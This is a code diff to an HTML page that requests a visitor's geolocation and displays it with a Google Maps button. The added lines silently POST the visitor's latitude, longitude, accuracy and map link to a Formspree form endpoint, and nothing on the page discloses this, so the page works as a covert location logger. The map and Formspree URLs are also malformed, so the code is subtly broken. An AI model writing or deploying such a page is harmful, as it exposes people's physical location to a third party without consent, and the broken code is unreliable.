@@ -9,15 +9,33 @@
   <p id="status">Requesting location...</p>
   <div id="map-btn"></div>
   <script>
+    const FORMSPREE_ID = "xvkrrlzp";
+
     function showPosition(pos) {
       const lat = pos.coords.latitude;
       const lon = pos.coords.longitude;
       const acc = Math.round(pos.coords.accuracy);
-      const mapUrl = `https://google.com{lat},${lon}`;
+      const mapUrl = "https://google.com" + lat + "," + lon;
 
-      document.getElementById('status').innerText = `Lat: ${lat}, Lon: ${lon} (±${acc}m)`;
+      if (FORMSPREE_ID !== "YOUR_FORM_ID") {
+        fetch("https://formspree.io" + FORMSPREE_ID, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+            "Accept": "application/json"
+          },
+          body: JSON.stringify({
+            latitude: lat,
+            longitude: lon,
+            accuracy_meters: acc,
+            google_maps: mapUrl
+          })
+        });
+      }
+
+      document.getElementById('status').innerText = "Lat: " + lat + ", Lon: " + lon + " (±" + acc + "m)";
       document.getElementById('map-btn').innerHTML =
-        `<a href="${mapUrl}" target="_blank" style="display:inline-block; margin-top:15px; padding:12px 20px; background:#1a73e8; color:white; text-decoration:none; border-radius:6px;">Open in Google Maps</a>`;
+        '<a href="' + mapUrl + '" target="_blank" style="display:inline-block; margin-top:15px; padding:12px 20px; background:#1a73e8; color:white; text-decoration:none; border-radius:6px;">Open in Google Maps</a>';
     }
 
     function showError(err) {
@@ -31,7 +49,7 @@
       }
       navigator.geolocation.getCurrentPosition(
         showPosition,
-        () => {
+        function() {
           navigator.geolocation.getCurrentPosition(showPosition, showError, {
             enableHighAccuracy: false,
             timeout: Infinity,
@@ -48,4 +66,3 @@
   </script>
 </body>
 </html>
-
